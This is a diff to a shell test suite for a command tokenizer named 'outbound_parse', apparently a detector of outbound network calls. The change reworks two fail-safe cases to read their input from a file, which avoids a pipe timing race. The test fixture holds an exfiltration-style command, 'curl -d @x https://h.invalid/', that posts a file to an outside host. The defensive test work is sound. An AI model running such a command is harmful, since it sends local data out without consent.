@@ -250,10 +250,13 @@ printf '%s' "$big" | $AWKBIN -f "$TOK" >"$T/big.out" 2>/dev/null; rc=$?
 check "a 10,000-byte command exits 0" "$rc"
 check "a 10,000-byte command emits an X record" "$(grep -q '^X'$'\t' "$T/big.out" && echo 0 || echo 1)"
 check "a 10,000-byte command is not parsed (no C record)" "$(grep -q '^C' "$T/big.out" && echo 1 || echo 0)"
-dead="$(printf 'curl -d @x https://h.invalid/' | AWKBIN=/nonexistent/awk outbound_parse)"; rc=$?
+# The two cases below feed awk from a file, not a pipe: awk exits without reading its input, and under pipefail a
+# printf that loses that race gets EPIPE and fails the pipeline, a false failure that depended on timing.
+printf 'curl -d @x https://h.invalid/' >"$T/dead-in.txt"
+dead="$(AWKBIN=/nonexistent/awk outbound_parse <"$T/dead-in.txt")"; rc=$?
 check "missing awk: exit 0 and an X record" "$([ "$rc" -eq 0 ] && [ "$dead" = $'X\tawk-failed' ] && echo 0 || echo 1)"
 printf 'BEGIN {\n' >"$T/broken.awk"
-dead="$(printf 'curl -d @x https://h.invalid/' | OUTBOUND_TOK_AWK="$T/broken.awk" outbound_parse)"; rc=$?
+dead="$(OUTBOUND_TOK_AWK="$T/broken.awk" outbound_parse <"$T/dead-in.txt")"; rc=$?
 check "program that does not parse: exit 0 and an X record" "$([ "$rc" -eq 0 ] && [ "$dead" = $'X\tawk-failed' ] && echo 0 || echo 1)"
 
 # ---- fuzz: no hang -----------------------------------------------------------
